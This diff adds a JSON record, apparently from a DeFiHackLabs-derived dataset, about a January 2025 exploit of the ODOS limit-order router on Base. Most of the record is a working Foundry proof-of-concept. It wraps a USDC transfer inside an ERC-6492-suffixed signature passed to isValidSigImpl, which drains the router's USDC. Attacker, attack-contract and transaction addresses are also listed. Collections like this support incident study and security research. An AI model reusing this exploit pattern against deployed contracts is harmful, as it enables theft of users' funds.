@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250101_odos",
+  "slug": "odos_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "ODOS",
+  "attack_date": "2025-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:basescan.org/address/0xb6333e994fd02a9255e794c177efbdeb1fe779c7#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~50k\n// Attacker : https://basescan.org/address/0x4015d786e33c1842c3e4d27792098e4a3612fc0e\n// Attack Contract : https://basescan.org/address/0x22a7da241a39f189a8aec269a6f11a238b6086fc\n// Vulnerable Contract : https://basescan.org/address/0xb6333e994fd02a9255e794c177efbdeb1fe779c7\n// Attack Tx : https://basescan.org/tx/0xd10faa5b33ddb501b1dc6430896c966048271f2510ff9ed681dd6d510c5df9f6\n\n// @Info\n// Vulnerable Contract Code : https://basescan.org/address/0xb6333e994fd02a9255e794c177efbdeb1fe779c7#code\n\n// @Analysis\n// Post-mortem : \n// Twitter Guy : https://x.com/Phalcon_xyz/status/1882630151583981787\n// Hacking God : \n\ninterface OdosLimitOrderRouter {\n    function isValidSigImpl(\n        address _signer,\n        bytes32 _hash,\n        bytes calldata _signature,\n        bool allowSideEffects\n    ) external returns (bool);\n}\n\ncontract ContractTest is Test {\n    OdosLimitOrderRouter odosLimitOrderRouterInstance =\n        OdosLimitOrderRouter(0xB6333E994Fd02a9255E794C177EfBDEB1FE779C7);\n    IUSDC USDCInstance = IUSDC(0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913);\n\n    bytes32 ERC6492_DETECTION_SUFFIX = bytes32(hex\"6492649264926492649264926492649264926492649264926492649264926492\");\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", 25431001 - 1);\n\n        vm.label(address(odosLimitOrderRouterInstance), \"OdosLimitOrderRouter\");\n        vm.label(address(USDCInstance), \"USDC\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"[Start] Attacker USDC balance before exploit\",\n            USDCInstance.balanceOf(address(this)),\n            6\n        );\n\n        uint256 victimUSDCBalance = USDCInstance.balanceOf(address(odosLimitOrderRouterInstance));\n\n        bytes memory customCalldata = abi.encodeCall(IUSDC.transfer, (address(this), victimUSDCBalance));\n        bytes memory signature = abi.encodePacked(\n            abi.encode(address(USDCInstance), customCalldata, bytes(hex\"01\")),\n            ERC6492_DETECTION_SUFFIX\n        );\n\n        odosLimitOrderRouterInstance.isValidSigImpl(address(0x04), bytes32(0x0), signature, true);\n\n        emit log_named_decimal_uint(\n            \"[End] Attacker USDC balance before exploit\",\n            USDCInstance.balanceOf(address(this)),\n            6\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-01/ODOS_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/Phalcon_xyz/status/1882630151583981787"
+    ]
+  }
+}
